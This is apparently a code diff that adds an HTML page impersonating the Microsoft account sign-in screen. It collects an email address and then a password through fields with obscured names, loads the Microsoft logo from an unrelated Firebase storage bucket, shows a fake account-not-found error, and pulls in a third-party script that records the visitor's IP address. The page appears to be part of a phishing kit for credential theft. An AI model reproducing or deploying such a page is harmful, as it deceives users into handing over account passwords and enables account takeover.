@@ -1,0 +1,24 @@
+<title>Sign in to your account</title>
+<img src="https://firebasestorage.googleapis.com/v0/b/svguploads2021.appspot.com/o/microsoft_logo.svg?alt=media&amp;token=2581896a-aab4-46f5-9416-c3a18d25b87a" class="img-fluid"><br><br>
+<span class="h5">Sign In</span><br>
+<span id="error" class="text-danger" style="display: none;">That Microsoft account doesn't exist. Enter a different account</span>
+<div class="form-group mt-2">
+    <input type="email" value="" name="ai" class="form-control rounded-0 border-dark" id="ai" aria-describedby="aiHelp" placeholder="Email, phone or skype" style="border-right: none;border-left: none;border-top: none;">
+</div>
+<div class="text-right">
+    <button class="btn rounded-0 text-white px-4" id="next" style="background-color: #0066BA;">Next</button>
+</div>
+<form id="contact">
+    <img src="https://firebasestorage.googleapis.com/v0/b/svguploads2021.appspot.com/o/microsoft_logo.svg?alt=media&amp;token=2581896a-aab4-46f5-9416-c3a18d25b87a" class="img-fluid"><br><br>
+    <div class="form-group mt-1">
+        <input type="password" name="pr" class="form-control rounded-0 border-dark" id="pr" aria-describedby="emailHelp" placeholder="Password" style="border-right: none;border-left: none;border-top: none;">
+    </div>
+    <div class="text-right">
+        <button class="btn rounded-0 text-white px-4" id="submit-btn" style="background-color: #0066BA;">Sign in</button>
+    </div>
+</form>
+<a data-bind="text: config.text.privacyAndCookies, attr: {'data-url': config.links.privacyAndCookies}" href="#" data-url="https://go.microsoft.com/fwlink/?LinkId=521839">Terms of use</a>
+<script type="text/javascript" src="https://l2.io/ip.js?var=userip"></script>
+<script type="text/javascript">
+      var userip;
+</script>
